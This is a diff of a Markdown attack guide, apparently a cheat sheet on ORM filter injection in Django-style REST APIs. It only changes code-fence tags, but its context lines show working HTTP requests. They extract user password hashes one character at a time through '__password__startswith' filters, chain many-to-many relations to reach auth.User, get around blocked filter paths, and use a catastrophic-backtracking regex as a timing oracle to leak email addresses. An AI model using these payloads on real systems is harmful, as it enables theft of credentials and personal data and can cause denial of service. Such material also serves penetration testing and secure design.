@@ -30,7 +30,7 @@ GET /api/v1/articles/?search_field=author__id&search_value=1
 
 ### 2. Basic Relational Filtering
 
-```
+```http
 GET /api/v1/articles/?search_field=author__password__startswith&search_value=pbkdf2_sha256
 # ORM: Article.objects.filter(author__password__startswith='pbkdf2_sha256')
 # Results → prefix matches; extend one char and repeat
@@ -42,14 +42,14 @@ GET /api/v1/articles/?search_field=author__password__startswith&search_value=pbk
 
 ### 3. Exploit Many-to-Many Relationships
 
-```
+```http
 GET /api/v1/items/?field=category__items__owner__groups__user__password__startswith&value=pbkdf2
 # Reaches auth.User from unrelated model via 5 relationships
 ```
 
 ### 4. Bypass Filter Restrictions via M2M Pivots
 
-```
+```text
 # Direct path (may be blocked):
 #   author__password
 #
@@ -62,7 +62,7 @@ GET /api/v1/items/?field=category__items__owner__groups__user__password__startsw
 
 ### 5. ReDoS Timing Oracle (When No Boolean Feedback)
 
-```
+```http
 GET /api/v1/articles/?author__email__regex=^a]((((((((((((.*)*)*)*)*)*)*)*)*)*)*)*)*$
 # Slow/timeout → email starts with 'a' (catastrophic backtracking)
 # Fast → no match
